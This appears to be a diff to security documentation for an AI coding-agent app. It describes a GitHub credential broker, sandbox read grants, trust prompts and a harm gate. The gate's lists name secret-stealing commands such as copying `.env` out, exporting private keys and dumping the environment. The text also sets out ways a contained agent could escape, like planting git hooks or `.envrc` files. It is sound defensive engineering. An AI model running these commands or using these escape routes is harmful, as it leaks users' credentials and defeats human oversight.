+Unattended default-branch refresh uses a cache-only askpass lease: it reuses answers
+the person remembered in Copse, but never opens or waits for an authentication or
+host-trust dialog. Missing credentials leave the cached tip unchanged and report
+the failed refresh, with URL userinfo removed from the background warning.
+Existing configured helpers and SSH agents can still refresh it.
+When the session cache has no remembered answers, SSH uses batch mode and skips
+password and keyboard-interactive prompts. A warm cache enables the trusted
+helper with one prompt attempt per authentication method; it does not prove a
+matching answer for this destination. Missing or stale answers can still be
+submitted, and keyboard-interactive may request several answers in one attempt.
+Failed background Git commands and expired askpass leases retire only the
+current session answers actually served to that invocation. This is conservative:
+a later Git error can evict a credential even after successful authentication.
+Explicit `git_fetch` and foreground push keep their normal authentication path;
+the background-only interaction policy adds no network or shell approval grant.
+
+## Brokered GitHub credentials (experimental)
+
+Settings → Experimental → **Brokered GitHub credentials** (`githubCredentialBrokerEnabled`, off by
+default) changes how agent shell commands and background tasks on this computer receive GitHub
+authority ([plan R2](plans/execution-runtime-security.md#r2--brokered-local-egress-and-credentials)).
+While it is on, an in-turn local `run_shell` / `run_background` child never receives `GH_TOKEN`,
+`GITHUB_TOKEN`, `GH_ENTERPRISE_TOKEN` or `GITHUB_ENTERPRISE_TOKEN`, whether they come from Copse's
+own environment or a caller overlay. A contained child that can reach the broker instead gets
+one grant: a private `GH_CONFIG_DIR` under `~/.copse/run/` whose `http_unix_socket` points at a
+socket for that execution alone, plus a random capability as `GH_TOKEN`. No sandbox profile
+grants writes there, so one contained command cannot move or replace another execution's grant. `gh` sends its
+requests over that socket. The broker in the main process attaches the user's github.com login
+(`GH_TOKEN`, then `GITHUB_TOKEN`, then `gh auth token --hostname github.com`; never an Enterprise
+token) and replays the request to `https://api.github.com`.
+
+- **Who gets a grant.** Only a contained command, and every grant is read-only: GET or HEAD plus
+  a GraphQL `query` POST. The broker itself refuses to issue one for any other profile. A
+  contained command gets it only while `gh_api_read` itself would run without a prompt:
+  `gh` is available, the tool's per-tool permission is neither Ask nor Block, and no draft plan or
+  read-only run withholds it. Otherwise the contained command loses the raw tokens and gets no
+  grant. The read authority is not limited to the agent's own `gh` call: every process the
+  contained command starts (a test runner, a package script, a hook) can use the grant until the
+  command exits. Each request re-checks the setting and `gh_api_read`'s per-tool permission, so
+  turning the setting off or setting the tool to Ask or Block withdraws every live grant at once.
+  Requests must be plain REST paths, checked as `gh_api_read` checks its endpoint (no `.` or `..`
+  segments), and a `gh auth token` lookup is reused for at most 30 seconds, so a `gh auth logout`
+  reaches the broker too. The broker relays at most 16 MiB of decoded response per request and
+  answers 502 above that, and serves at most 16 requests at once across all grants (429 beyond). It aborts an upstream request that takes longer than 60 seconds (504), and releasing a grant aborts that grant's requests still in flight, so a stalled upstream cannot hold a slot. A request keeps its slot until the client has taken the relayed body, and a client that has not taken it within 60 seconds is disconnected, so a command that stops reading cannot queue response after response in Copse. An automation run's commands get no grant at all
+  ([decision 11](plans/execution-runtime-security.md#binding-decisions)); they still lose the raw
+  tokens. Neither does a contained background task that binds a port: it runs in its own host
+  process, which drops the raw token variables from its own environment and the task's.
+- **A command approved outside the sandbox is not brokered.** It runs with the account's normal
+  GitHub access, the same as with the setting off: it gets no grant and keeps the real `gh` config
+  directory, so `gh` uses its own on-disk login (`gh auth login`). That keeps working what a grant
+  would break: `gh` following a redirect to `codeload.github.com` or `*.githubusercontent.com`
+  (run logs, release and archive downloads) and `gh auth git-credential` for `git` over HTTPS. It
+  still loses the four raw token variables, so where one of them is the account's only GitHub
+  login, such a command has none.
+- **Refusals.** Any `Host` other than `api.github.com`, a missing or foreign capability, an expired
+  or released grant (one hour, or the process's exit), any method but GET or HEAD (decided
+  before any body is read), GraphQL other than a query in a POST body, more
+  than 16 requests in flight on one grant (429), a request whose headers and body take longer than
+  30 seconds (408), and an oversized body. The broker never follows a redirect, so the credential
+  is never sent to a redirect target. It drops `content-encoding` and method-override request
+  headers, so GitHub receives the body and method the broker checked.
+- **A contained write still offers the retry.** A contained `gh` write gets the broker's 403, which
+  the OS sandbox never sees. Its output matches a [denial signature](#strict-mode-and-expected-blocks),
+  so the shell tool offers the usual prompt to run the command outside the sandbox, where it is not
+  brokered.
+- **Audit.** `execution-grant`, `credential-use` (method, host, status, byte counts) and
+  `network-access` (`blocked`) decision lines, bound to the turn's principal. Each grant writes
+  the first 20 `credential-use` and 20 `network-access` lines, then only counts them, and one
+  summary line per kind gives the count when the grant ends. They name the credential by the
+  opaque reference `github:user-login`; neither the token nor the capability is recorded.
+- **Where it applies.** A contained command reaches the grant's socket only on macOS, where
+  Seatbelt admits that one socket path. On Linux, bubblewrap's seccomp filter refuses every
+  AF_UNIX socket, so a contained command gets no grant. It still loses the raw token, and it had
+  no network anyway.
+- **Separate turn processes:** the experimental turn worker/resident turn host and the headless
+  agent host do not register this broker. Their contained commands fail closed with no grant;
+  general credential sanitation still applies. These processes need their own reviewed broker
+  registration before they can use this feature.
+- **Limits.** The setting contains nothing outside the sandbox: such a command reaches other
+  origins directly and uses `~/.config/gh` itself. It removes the raw token variables from that
+  command's environment, not the login from the host. Inside the sandbox, `git` over HTTPS and
+  `gh auth git-credential` are not brokered. Interactive terminals, SSH workspaces and ACP agents
+  are not brokered at all.
+
 ## Read access outside the project
 
 A command that only reads fully-accounted-for paths outside the project receives the narrower
@@ -905,6 +1345,101 @@ or prevent it from following links beyond an approved directory.
 The in-memory grant disappears on restart. The decision record does not: an answer appends a
 `decision` spine event at `scope: external-read`, including the paths and whether the grant was
 remembered. Each later allowed command records a verdict sourced to `read-outside-grant`.
+
+## Sandbox read access
+
+Settings → Permissions → **Sandbox read access** lists the folders outside the project that a
+sandboxed command may read without asking. Every group is read-only: nothing here adds an
+`allowWrite` entry or network access. Two consumers agree on the same roots, exactly as they do for
+an invoked skill's directory: the seatbelt overlay (`workspaceSandboxOverlay`) adds each root under
+home to `allowRead`, and the shell-scope classifier (`shell-guard-environment.ts`) lists every root
+as a standing read root (`ShellScopeEnvironment.standingReadRoots`). Unlike the chat store and skill
+roots, which count only for structurally read-only commands, a path under a standing root is
+contained whatever role it plays: the program being run
+(`~/.local/share/fnm/node-versions/v24/installation/bin/node --version`), a value assigned to a
+variable (`DEVELOPER_DIR=/Applications/Xcode.app/Contents/Developer swift --version`), or an operand
+of any command (`plutil -p /Applications/Xcode.app/Contents/Info.plist`). It never counts as a
+redirect target, nor anywhere on a line that runs a file-writing command (`cp`, `mv`, `rm`, `touch`,
+`mkdir`, `ln`, `tee`, `rsync`, `tar`, `sed -i`, …), a git subcommand that is not a read
+(`git -C ~/code/sibling commit`), a `gh` command that is not a read (`gh release create`), or release
+work from `release-actions.ts` (`sign_update`, `make ship-release`, a tag push, a secret fed in
+through `<`), nor on a line with a dangerous-in-sandbox reason. The sandbox would only block those
+steps and offer a retry outside, so the line keeps its outside-path reason and asks first. A
+credential path inside a root never counts.
+
+| Group (setting)                                                   | Default | What it covers                                                                                                                                                                                                                                                                      |
+| ----------------------------------------------------------------- | ------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| Toolchains and SDKs (`sandboxReadToolchains`)                     | on      | `/Applications/Xcode*.app`, `/Library/Developer/CommandLineTools`, Homebrew (`/opt/homebrew`, `/usr/local/Homebrew`, `/usr/local/Cellar`, linuxbrew, `$HOMEBREW_PREFIX`), `$DEVELOPER_DIR`, and installs under nvm, fnm, Volta, asdf, mise, rbenv, pyenv, uv, bun, cargo and rustup |
+| Package caches and build logs (`sandboxReadCaches`)               | on      | npm `_cacache`/`_logs`, the pnpm store, Yarn, pip, uv, Cargo `registry`/`git`, the Go module and build caches, Gradle, Maven and CocoaPods (not Xcode DerivedData or crash reports, which hold every project's build products and process data)                                     |
+| Folders you approved for a project (`sandboxReadApprovedFolders`) | on      | Folders remembered per project from the read prompt (below)                                                                                                                                                                                                                         |
+| Workspace only (`sandboxReadWorkspaceOnly`)                       | off     | Lockdown: every group above is off whatever its own switch says                                                                                                                                                                                                                     |
+
+Roots are resolved from `project-sandbox/sandbox-read-access.ts` and pass the toolchain read guard
+(`toolchain-read-guard.ts`): only existing directories count, and one that is home, an ancestor of
+home, or that contains or sits inside a credential store (`~/.npmrc`, `~/.ssh`, `~/Library/Keychains`,
+`~/.copse`, `$CARGO_HOME/credentials.toml`, …) is dropped. Roots outside home were already readable
+inside the sandbox, which denies only home; for them the change is that a read stops prompting.
+Workspace only does not deny system folders such as `/usr`, which a contained command still needs.
+The existing grants that let a contained command start Node, Rust, Corepack, fnm, pyenv, uv and bun
+(`resolveNodeToolchainAllowRead` and its siblings) are unaffected by these switches.
+
+**Folders approved for a project.** The read prompt's primary action stays **Allow reads for this
+chat**. When every target of a read-outside-the-project command is an existing directory the guard
+accepts (never a browser profile or desktop keyring folder, such as `~/.mozilla`, Chrome's profile
+folder or `~/.local/share/keyrings`), outside Copse's own profile folder (`~/.copse` or
+`$COPSE_DIR`), and the project holds fewer
+than 64 folders, the prompt also shows an unticked box, **Keep this folder readable in every chat in
+this project**. Approving with it ticked stores the folder's canonical path under
+`sandboxReadProjectFolders`, keyed by project root like remembered port binding, so every thread of
+that project reads it from then on, across restarts, and no other project does. It grants only the
+project folder, not also a chat grant, so removing the folder in Settings or turning on Workspace only
+stops every thread at once, the one that approved it included. Files, globs and folders the guard
+refuses get no box; nor does any approval while the group is off. A stored folder whose realpath has
+moved, or that now covers a credential store, is skipped until approved again; it is never
+re-resolved to its new target. The renderer can remove a folder (`settings:revoke-sandbox-read-folder`)
+but never add one. A chat's own grants (the primary action) still last for that chat under Workspace
+only.
+
+Inside an approved folder the overlay denies credential names: `.env`, `.env.*`, the key and
+keystore suffixes (`.pem`, `.key`, `.p12`, `.pfx`, `.jks`, `.keystore`, `.ppk`, `.asc`, `.p8`),
+`id_*`, `*secret*`, `*credential*`, `.npmrc`, `.netrc` and the other `SENSITIVE_BASENAMES`, browser and
+keyring stores (`logins.json`, `key4.db`, `cookies.sqlite`, `Login Data`, `Cookies`, `Local State`,
+`*.keyring`, `*.keychain-db`), and the
+`.ssh`, `.aws`, `.gnupg`, `.kube`, `.docker` and other credential directories at any depth, all in
+any letter case. The list is a superset of what `sensitiveTargetReason` calls a credential, and a
+test holds the two together.
+
+- **macOS.** The denies are case-insensitive globs (`*.[pP][eE][mM]`). ASRT emits glob denies after
+  its allow block, so they win (seatbelt is last-match-wins).
+- **Linux.** bubblewrap takes no globs, and ASRT's own expansion returns no paths at all when any
+  directory under the folder is unreadable. So Copse walks the folder itself at spawn
+  (`approvedFolderLinuxDenies`) and denies the concrete paths it finds. An unreadable directory is
+  denied whole and the walk goes on. Any other walk error, more than 200,000 entries, or more than
+  2,000 denies leaves the folder out of `allowRead` entirely rather than allow it without its
+  denies. A walk is reused for 10 seconds, so a burst of spawns walks once, and never after: a
+  credential file created inside the folder is denied to every command spawned more than 10 seconds
+  later. The list is a snapshot: a credential file created while a command runs, or within those 10
+  seconds, is not denied to that command.
+
+A directory listing still shows a denied file's name, since seatbelt allows directory metadata reads
+once any deny exists; its contents stay unreadable. The default groups (toolchains, caches) get no
+such denies, which is why they hold only installs and package caches. Folders outside home are
+readable inside the sandbox whether approved or not, and no credential list applies to them.
+
+**No read grant answers an outside retry.** A sandbox block in a contained run never turns into an
+outside-sandbox retry on the strength of a read grant, a chat's or a project's:
+`promptUnsandboxedShell` no longer consults them, and a run that was contained only because its
+outside paths sit under standing roots (`reliesOnStandingReadRoots`) has its retry asked
+interactively, Guarded YOLO's runner-evidence path and replay leases included. The retry runs where
+those denies do not exist, so it is always the user's call.
+The classifier never treats a credential path as a contained read, even inside a contained root, so
+`cat ../sibling/.env` asks instead of failing EPERM.
+
+The decision log records the grant: the answered prompt writes its usual `remembered: true` line,
+and a second `external-read` line sourced `project-read-grant` names the folders kept for the
+project. A later read the read-outside proof accepts under an approved folder records a verdict
+sourced `project-read-grant`. A read the classifier already ran contained records nothing, like any
+other contained command. Removing a folder in Settings is not logged: it happens outside any thread.
 
 ## Native commits and signing
 
@@ -997,10 +1532,12 @@ Unknown flags, shell expansions, scripts, and compound commands retain the gener
 These explanations are presentation only and never authorize or reroute a command.
 
 Remembered tool approvals cover the exact tool with other arguments; schedule grants cover
-future runs of the named schedule. The outside-project read grant still covers all eligible
-outside-project reads for the chat, not only the paths currently displayed. Its primary action
-is labeled “Allow reads for this chat”; the secondary action approves just the displayed command.
-Batch and Activity views use the same advice, complete details, and footer as individual prompts.
+future runs of the named schedule. An outside-project read grant covers the named approved files
+and directories for that chat, including eligible descendants of approved directories. Other paths
+ask again. The collapsed card shows “Allow reads for this chat” as its sole primary approval action.
+After “Show details”, “Approve this command” is primary and “Allow reads for this chat” is secondary.
+The per-command action approves only the displayed command. Batch and Activity views use the same
+advice, complete details, and footer as individual prompts.
 
 Classifier reasons are **identifiers, not copy**. The regex pass and the token pass share them
 verbatim so the two dedupe against each other, and every answered prompt writes them into the
@@ -1032,6 +1569,33 @@ Prompts that offer a sandbox escape name no platform: they appear only while a p
 active, which is seatbelt on macOS and bubblewrap on Linux. `permission-policy.ts` owns the
 up-front prompts and `sandbox-failure.ts` the after-a-block retry; the `expects_sandbox_block`
 wording stays an expectation, per the section above.
+
+### When missing workspace trust is the reason
+
+Workspace trust is off for every project until the user turns it on, and while it is off the
+auto-approval tiers and trusted-command routing never apply. A shell prompt says so when trust is
+the only closed gate: `workspaceTrustWouldAutoApprove` (`auto-approval-config.ts`) runs the same
+classifier with the trust gate removed and offers the run's project root only when auto-run is on,
+the project sandbox is active, the configured level covers the command, the run is not under an
+explicit host trust profile, and the policy is not Always ask. The in-sandbox prompt, the up-front
+escalation and the after-a-block retry carry that root as `workspaceTrustOffer`; the package-install,
+dangerous-command, Guarded YOLO and expected-block prompts never do. Trusted-command routing is not
+counted, so a prompt that only a trusted-command grant would remove does not make the claim.
+
+The desktop prompt states that Copse is asking because the project isn't trusted and shows
+**Trust project…**, only when every batched request carries the same root. The button opens the same
+consent as Sources (instructions, MCP servers, hooks including `sandbox: false` ones, and the shell
+tiers), naming the project. `workspace:trust-offer-details` reads that name and those hooks from the
+prompt's own root, not the process-global workspace, so with several windows the consent describes
+the project that will be trusted. On yes the renderer sends only the prompt's id; `workspace:trust-from-approval` trusts the root
+main attached to that still-open request, so no renderer-chosen path can be trusted, and an answered
+or withdrawn prompt trusts nothing. Trusting does not answer the prompt: the user still runs or
+rejects that command. Interactive remote clients see the prompt without the offer.
+
+Adding a local project with Open folder or New project offers trust once, with **Not now** as the
+other answer and the keyboard default, since the user did not ask for this dialog. Declining leaves the project untrusted and is not asked again when the same folder is
+reopened; SSH projects and recovered or relocated projects are not offered. Copse has no clone flow,
+so it never trusts a cloned repository on its own.
 
 ## Worktree preparation capability
 
@@ -1094,6 +1658,39 @@ Later project-sandbox shell commands receive read-only cache access and matching
 cache variables without changing their install policy. Offline preparation blocks network for every
 subprocess using kernel isolation with no proxy ports or sockets; other agents' network grants
 cannot widen this boundary. Missing runtime versions or offline inputs fail with remediation.
+Node preparation resolves PATH directory aliases and grants the canonical executable files and recognized
+npm/Corepack/package-manager implementation trees. When the command is a Volta, asdf, or mise shim
+in that manager's own shim directory, it also grants the manager's shim and install subtrees
+(Volta `bin` and `tools`; asdf `shims`, `installs`, `plugins`, `bin`, and `lib`; mise `shims`,
+`installs`, and `plugins`), read-only, since the shim runs an install it cannot otherwise reach. It
+does not grant a whole fnm registry, installation parent, manager data root, or home directory.
+Both the manager root and every subtree are checked after resolving aliases. A subtree that leaves
+the canonical manager root, resolves to that root itself, or names a credential store earns no
+recursive grant, including through its original alias. Relocate the whole manager data root rather
+than linking an individual install subtree outside it. Executable aliases into credential paths
+are not granted or linked into the preparation PATH.
+Toolchain file targets must be regular executables. Known Codex/Claude and configured
+Copse/XDG/Cargo credential stores, their aliases and ancestors are excluded. Grants name the
+checked canonical paths, omitting extra exceptions already covered by the workspace or cache.
+This is a point-in-time check: replacing a canonical path or its ancestors before ASRT constructs
+the profile still races; it does not pin filesystem identity atomically.
+Known credential-location overrides checked in both the host and child environment are
+`CODEX_HOME`, `CLAUDE_CONFIG_DIR`, `CLAUDE_SECURESTORAGE_CONFIG_DIR`, `GH_CONFIG_DIR`,
+`DOCKER_CONFIG`, `GNUPGHOME`, `AWS_SHARED_CREDENTIALS_FILE`, `AWS_CONFIG_FILE`,
+`GOOGLE_APPLICATION_CREDENTIALS`, `CLOUDSDK_CONFIG`, `NPM_CONFIG_USERCONFIG`,
+`npm_config_userconfig`, `PIP_CONFIG_FILE`, each `KUBECONFIG` entry, XDG credential locations under
+`XDG_CONFIG_HOME`, Cargo credential/config files under `CARGO_HOME`, and Copse stores resolved
+through `COPSE_DIR`, `COPSE_PANEL_USER_DATA` and `COPSE_WORKSPACE_DIR`. This is a bounded known-store
+policy, not arbitrary secret discovery; unclassified data inside an allowed cache remains readable.
+Neither sandbox can start fnm's own PATH symlinks. bubblewrap bind-mounts a granted file through
+its symlink, which turns fnm's `bin/npm` into a copy whose relative requires break. Seatbelt checks
+read access on every symlink the kernel follows, not only on its target, so `env node` (every npm
+and Corepack shebang) cannot start `bin/node` inside the denied installation although its canonical
+executable is granted; `execvp` then reports `env: node: No such file or directory`. On both
+platforms the contained process therefore finds these commands first through private symlinks in
+its scratch directory that point at the canonical executables. Only the confined command gets them
+on its PATH: contained steps can write scratch, and the unconfined wrapper shell looks up ASRT's
+bare `env` launcher on its own PATH before the sandbox applies.
 Runtime installation/version switching and Windows sandbox support remain separate capabilities.
 
 ## Guarded YOLO
@@ -1239,6 +1836,53 @@ While active:
     `influx` verbs that write or delete (`write`, `delete`, `restore`, …) and SQL run
     from a file or stdin (`psql -f`, `mysql db < dump.sql`, `cat dump.sql | psql db`);
   - filtering shell history for a secret-named word (`history | grep -i token`);
+  - release work (`release-actions.ts`): loading a secret file into the shell (`. ./.env.release`,
+    `source .env`, including inside `bash -c` or after `if`), release signers (`sign_update`,
+    `generate_keys`, `minisign`, `signify`, `codesign --sign`/`-fs`, `gpg --sign`/`-ab`,
+    `xcrun notarytool submit`; `--help` alone and ad-hoc `codesign --sign -` run), a task-runner or
+    package-script target that starts with `ship`, `release`, `publish`, `deploy`, `notarize` or
+    `upload` (`make ship-release`, `npm run release:mac`; `make -n`/`--dry-run` runs), pushing a tag
+    (`refs/tags/…`, `tags/…`, `tag <name>`, a version-shaped ref such as `v1` or `v1.7.0`, `--tags`,
+    `--follow-tags` and the prefixes git accepts for them), a push that rewrites or deletes remote
+    refs (`--mirror`, `--prune`, `--delete`, a `+` refspec), moving a tag (`git tag --force`), a
+    `git -c` or `--config-env` override of `credential.*`, `core.sshCommand`, `core.askPass`,
+    `core.fsmonitor`, `core.hooksPath` or an `include` (also as a lasting `git config` write), a
+    `GIT_ASKPASS`/`SSH_ASKPASS`/`GIT_SSH`/`GIT_SSH_COMMAND` or `GIT_CONFIG_*` assignment, a secret
+    file fed through `<` or copied (`cp .env /tmp/e`, `cp -t /tmp .env`; making `.env` from
+    `.env.example` runs), `ssh-add` other than `-l`/`-L`, and `env` behind another wrapper
+    (`nohup env`). Replays of real history and a red-team set found each of these allowed
+    unsandboxed. The command line is all the gate sees: a tag push that `push.followTags` or a
+    `remote.<name>.push` refspec in git config adds is not caught, and the remote-write
+    auto-approval tier refuses each git spelling above;
+  - more release and secret work (`release-work.ts`), from a generated adversarial set: a registry
+    login handed a credential (`docker`/`podman`/`helm registry login --password-stdin` or `-p`),
+    `kubectl config view --raw`/`--flatten` (also after global flags and as `--raw=true`), a
+    private-key export (`gpg --export-secret-keys` and the prefixes gpg accepts, such as
+    `--export-secret-key`), a release tool (`goreleaser` with no subcommand or `release`,
+    `changeset publish` also through `pnpm`/`npx`, `semantic-release`, `release-it`; `--snapshot`
+    and `--dry-run` run), a git alias given with `-c` (expanded, following an alias that names
+    another, and asked about when `--config-env` supplies the body), and `GIT_TRACE_REDACT` set to
+    any value git reads as false (as an assignment or `export`, not in `echo`). Code handed to an
+    interpreter asks when it dumps the whole environment (`ENV.each`, `dict(os.environ)`,
+    `JSON.stringify(process.env)`), reads a file named like a secret (`.npmrc`, `.env`, a key), or
+    runs a literal program from an argv array (`subprocess.run(["gpg", "--detach-sign", f])`,
+    `execFileSync("gh", ["release", …])`), with adjacent string literals joined first
+    (`"rel" + "ease"`). These are regular expressions over source, a floor rather than a parser:
+    many other spellings of the same code are not caught. A program the code computes
+    (`sys.executable`) is not read;
+  - what a wrapper or task runner runs, looked through in this gate only (standard mode's argv
+    unwrapping is unchanged): `caffeinate`, `mise exec … --`, `asdf exec`, `corepack <manager>`,
+    `uv`/`poetry`/`pipenv`/`pdm`/`rye`/`hatch run` and `bundle exec`; and the recipe a `just`
+    recipe, a `task` Taskfile task or an npm/pnpm/yarn/bun script runs (including `pre`/`post`
+    scripts and the `pnpm <script>` shorthand), read from the nearest project file at or above the
+    directory a `cd` moved to, with its dependencies first. `set dotenv-load` (or a just
+    `--dotenv-path`) and a Taskfile `dotenv:` naming a secret file ask. A payload read this way
+    passes on refusals and every specific reason, but not "could not be inspected" uncertainty, git
+    clean-up inside the repository (`git clean`, `git reset --hard`), or a recursive delete of
+    literal paths inside the workspace (`rm -rf dist`): the gate never asked about those for the
+    invocation before. A delete outside the workspace, or of a variable or glob, still asks. The
+    reader does not follow `just --justfile`, `task --taskfile`, workspace filters (`pnpm -r`,
+    `--filter`) or Taskfile includes;
   - `find` deletions rooted outside the workspace (`find /x -exec rm {} +`,
     `find /x | xargs rm`), and `git filter-repo`.
 - Credential reads stay hard-denied when a redirect such as `2>&1` follows them and when the gate
@@ -1260,6 +1904,41 @@ While active:
   a prompt: a missing, slow or failing connection leaves the harm gate's allow standing. A command
   that stays inside the project sandbox is not asked. Every confirmation ends "Approve this command
   once?", because an ask-once prompt need not be destructive.
+- **Contain first (opt-in, off by default).** Settings → Permissions → Guarded YOLO → "Keep commands
+  in the project sandbox until you approve leaving" (`guardedYoloContainFirst`) trades prompts for
+  containment. With it on and the project sandbox running, a network or outside-workspace command
+  that is not on the trusted-command list starts inside the project sandbox whatever the harm gate
+  decided (`guardedYoloContainsShellCommand` in `command-routing-config.ts`). The gate, `run_shell`,
+  `run_background` and todo checks make that call on the same raw command, so the audit says
+  "project sandbox" for the same runs that get one, and the second opinion above is skipped for
+  them because there is no escape to screen. Leaving the sandbox then always reaches a person, and
+  only after a block the sandbox reported:
+  - `run_shell` offers its reactive retry on runner evidence (a recorded violation or wrapper
+    failure) or a known denial signature. Guarded YOLO's runner-evidence auto-approval is off, and
+    the retry prompt is interactive (`requireInteractiveApproval`): the auto-approval level, a
+    turn-tree replay lease and a standing read grant cannot answer it. A command contain-first
+    moved inside is offered that retry even when the static verdict alone would not offer it (a
+    network-only command would otherwise have run outside, so a contained network block is real).
+  - In `run_shell`, the agent's `expects_sandbox_block` hint is ignored: it neither moves a command
+    outside unasked nor asks up front. A denial this thread already approved (`denial-cache`) still
+    asks up front, interactively. `run_background`'s hint keeps its existing interactive up-front
+    prompt.
+  - `run_background` starts the command contained; `retry_of` after a reported block asks, as it
+    always does. A todo check has no retry, so a blocked check fails.
+  - A command whose harm-gate confirmation the user approves also starts contained, and asks again
+    if the sandbox blocks it.
+
+  With the setting on and **no** project sandbox (Windows, or a sandbox that failed to start), the
+  gate fails safe instead of acting as if the setting were off: a Guarded YOLO allow of a command
+  whose scope verdict is `external` or `ambiguous` becomes the harm gate's one-time confirmation,
+  as standard mode asks for such commands without a sandbox. A remote (SSH) workspace, where the
+  local sandbox never applies, is unchanged.
+
+  Trusted commands keep their unsandboxed routing, and ACP agents, which run commands in their own
+  process, are unchanged; the setting's description says both. The trade-off is stated there too: a
+  command the harm gate wrongly allowed cannot reach the rest of the machine or the network unasked,
+  but work that genuinely needs the network or other folders asks each time it runs.
+
 - A shell builtin that assigns variables for later commands (currently `printf -v`) requires the
   one-time harm confirmation; changing `PATH` can otherwise replace the command being authorized.
 
@@ -1407,7 +2086,22 @@ use the same Save dialog after checking the owning project and chat.
 ## Implementation map
 
 Sandboxed native commands and ACP processes redirect `TMPDIR`, `TMP`, `TEMP`, zsh's
-`TMPPREFIX` and `CLAUDE_CODE_TMPDIR` into the existing workspace scratch directory. zsh uses
+`TMPPREFIX` and `CLAUDE_CODE_TMPDIR` into the active thread's scratch under
+`workspace/tmp/threads/<thread-id-hash>`. Sandboxed PTYs use that assignment through the active
+thread execution context; host operations without a thread use the separate `workspace/tmp/host`
+leaf. Explicitly unsandboxed user Shells tabs preserve their original temp environment, including
+`TMPDIR`, `TMP`, `TEMP`, `TMPPREFIX` and `CLAUDE_CODE_TMPDIR`; they do not share the agent-writable
+scratch directory. The sandbox write grant,
+child environment and classifier resolve the same directory. Absolute scratch paths, including
+macOS `/var` and `/private/var` spellings, are recognized; sibling prefixes, another thread's
+directory and escaping symlinks retain outside-path classification. Setting `TMPDIR` in command
+text never grants a root. Grants are anchored to the trusted canonical store parent and fixed
+scratch components; validation refuses scratch symlinks and grant roots never follow a controlled
+leaf. The private ACP session-host request
+carries the main-owned thread identity so hosted agents resolve the same assignment; agent
+environment text supplies no scratch authority. For isolated loopback tasks, main selects the
+temp directory before crossing the process boundary; the host checks that choice against the
+carried filesystem overlay and uses the same read-only fallback. zsh uses
 `TMPPREFIX` for large heredocs independently of `TMPDIR`; leaving its default `/tmp/zsh` breaks
 patch commands even when every destination file is inside the workspace. This redirect does not
 widen the sandbox's writable roots or change the approval policy. When `COPSE_DIR` is reached
@@ -1434,7 +2128,9 @@ ASRT themselves (the port-binding, ACP session-host and ACP probe workers) start
 and get the same `PATH`. On Linux every ASRT config, and worktree preparation's direct bubblewrap
 wrap, also names `bwrap` and `socat` by absolute path (`sandbox-binaries.ts`): the first executable
 copy in `/usr/bin`, `/bin`, then the absolute entries of Copse's own `PATH`. When none exists the
-sandbox does not start, as when bubblewrap is not installed. macOS ASRT has no option for the path
+sandbox does not start, as when bubblewrap is not installed. The configs also name ASRT's
+`apply-seccomp` helper and its JVM proxy-agent jar explicitly; in a package both resolve to
+`app.asar.unpacked`, because bubblewrap cannot exec or bind a path inside `app.asar`. macOS ASRT has no option for the path
 of the `env` it starts with, so there that lookup searches the absolute `PATH` entries in order.
 
 On macOS the project seatbelt also allows writes to direct children of the per-user Darwin temp
@@ -1459,6 +2155,104 @@ plaintext tokens, so it is denied again inside that grant: on macOS ASRT emits t
 the allows, and on Linux it masks the file with `/dev/null` (a missing file cannot be created
 contained, because the directory is bound read-only).
 
+### Host-run configuration written by contained commands
+
+A contained command can write anything in its workspace, and some workspace files configure
+programs that run later outside the sandbox. ASRT's mandatory write denies cover only some of them
+(`.mcp.json`, `.claude/commands`, `.claude/agents`, `.git/hooks`, …), Copse keeps
+`allowGitConfig: true` so ordinary git work runs contained, and on Linux bubblewrap can deny only a
+path that already exists. So every agent command that runs contained (`run_shell`,
+`run_background`, hook commands) is wrapped in a snapshot-and-compare check
+([`workspace-integrity.ts`](../src/main/project-sandbox/workspace-integrity.ts)):
+
+- **What is guarded.** Only paths the command's own write policy lets it write: a change anywhere
+  else cannot be the command's, so the check never touches it. In a linked thread worktree that
+  leaves out the primary checkout's `.git/config`, `.git/hooks` and its siblings' admin
+  directories, which the contained profile denies; a `.git/hooks` the mandatory denies cover is
+  skipped too, except on Linux while it does not exist yet (bubblewrap can deny only existing
+  paths). Within that: agent and hook configuration in the workspace: `.claude/settings.json`,
+  `.claude/settings.local.json`, `.claude/hooks/`, `.codex/`, `.cursor/{mcp,hooks,cli,environment}.json`,
+  `.cursor/hooks/`, `.gemini/settings.json`, `.qwen/settings.json`, `.copse/hooks.json` and
+  `.copse/worktree-preparation.json`; and the shell hooks that run on `cd` in the user's own
+  terminal, outside any sandbox: direnv's `.envrc` and mise's `mise.toml`, `.mise.toml`,
+  `mise.local.toml`, `.mise.local.toml`, `.config/mise.toml`, `.config/mise/config.toml`,
+  `.config/mise/config.local.toml`, `mise/config.toml`, `.mise/config.toml` and the `conf.d/`
+  directories beside them (a previously trusted file can be rewritten), plus the files an existing
+  `.envrc` loads with `dotenv`, `dotenv_if_exists`, `source_env` or `source_env_if_exists`
+  (default `.env`), because direnv approves only `.envrc` itself. Git administration the command
+  can write: `config` and `config.worktree` of the checkout's git directory, each
+  `worktrees/*/config.worktree`, submodule `config` files and `hooks/` under `modules/`, a linked
+  worktree's `.git` pointer file, any file the config includes from inside the workspace, and the
+  directory `core.hooksPath` names when it is inside the workspace. So is the git administration of every
+  submodule the index lists that is checked out with its own `.git` (an embedded `.git` directory,
+  or the directory a `.git` file names), because a plain `git status` in the parent runs a status in
+  each one with that submodule's own config. `worktrees/` and `modules/` symlink entries are
+  guarded themselves. An existing submodule `.git` pointer or symlink is guarded along with its
+  canonical administration target; a new pointer or symlink is reverted. Includes are followed recursively,
+  including conditional includes and canonical targets behind existing links. A read-only outside
+  include is inspected too when it can lead back to writable workspace config; only paths the
+  command's write policy allows are guarded or restored. Before admission, an unreadable include,
+  a cycle, more than ten include levels, more than 128 config files or more than 16 MiB of config
+  bytes refuses the contained command rather than silently leaving part of the graph unguarded.
+  Included `core.worktree` or `core.bare` overrides, and relative hook paths whose checkout cannot
+  be resolved from administration metadata, also refuse admission. Every directory between the
+  workspace and a guarded path is
+  recorded too, so a planted symlink counts as a change. Every name in a guarded directory is
+  listed; past 20,000 entries the directory counts as changed and is rebuilt from the baseline.
+- **When it is checked.** The snapshot is taken before the command starts and compared when it
+  closes. Overlapping contained commands in one workspace share a baseline, and an unsandboxed agent
+  command first checks every workspace that still has a contained command running, so a background
+  task cannot leave a change for an agent command Copse launches outside the sandbox to pick up.
+  Nothing watches the files while a contained command runs: the user's own tools (an IDE's git
+  integration running `git status`, direnv or mise on `cd` in a terminal) run whatever a running
+  task has planted until the task ends or Copse launches something unsandboxed.
